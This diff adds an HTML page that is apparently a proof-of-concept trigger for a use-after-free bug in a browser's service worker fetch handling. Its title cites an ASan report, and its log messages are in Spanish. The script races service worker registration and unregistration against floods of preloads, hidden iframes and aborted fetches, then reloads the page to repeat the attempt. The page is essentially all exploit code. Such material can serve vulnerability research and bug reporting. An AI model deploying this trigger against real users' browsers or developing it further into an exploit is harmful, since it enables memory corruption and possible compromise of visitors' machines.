@@ -1,0 +1,38 @@
+<!doctype html><meta charset="utf-8"><title>SW UAF v5 - ASan 41485 + poc2</title>
+<h3>SW UAF v5 - OnFallback delete this / DispatchFetchEvent use this</h3>
+<pre id="log">registrando v5...</pre>
+<script>
+const log = m => document.getElementById('log').textContent += '\n' + m;
+(async () => {
+  await navigator.serviceWorker.register('/sw_router_worker.js');
+  await navigator.serviceWorker.ready;
+  log('worker v5 listo - :1433 :457 :796 :177');
+  for (let round = 0; round < 100; round++) {
+    for (let i = 0; i < 30; i++) {
+      const r = round + '_' + i;
+      const link = document.createElement('link');
+      link.rel = 'preload'; link.as = 'script'; link.href = '/mojo_157.html?r=' + r;
+      document.head.appendChild(link);
+      const img = new Image(); img.src = '/poc.html?r=' + r;
+      const f = document.createElement('iframe');
+      f.style.display = 'none'; f.src = '/mojo_157.html?r=' + r;
+      document.body.appendChild(f);
+      const c = new AbortController();
+      fetch('/mojo_157.html?r=' + r + '_f', {cache:'no-store', signal:c.signal}).catch(()=>{});
+      c.abort();
+      setTimeout(()=>{ f.src = 'about:blank'; f.remove(); link.remove(); }, 0);
+    }
+    if (round % 5 === 0) {
+      navigator.serviceWorker.getRegistration().then(reg => { if (reg) reg.unregister(); });
+      caches.delete('sw-uaf-v5');
+      await navigator.serviceWorker.register('/sw_router_worker.js');
+      await navigator.serviceWorker.ready;
+      log('round ' + round + ' listo - controller desconectado y re-registrado');
+    }
+    if (round % 10 === 0) log('round ' + round + ' listo');
+    await new Promise(x => setTimeout(x, 10));
+  }
+  log('fin, recargando');
+  setTimeout(()=>location.reload(), 500);
+})();
+</script>
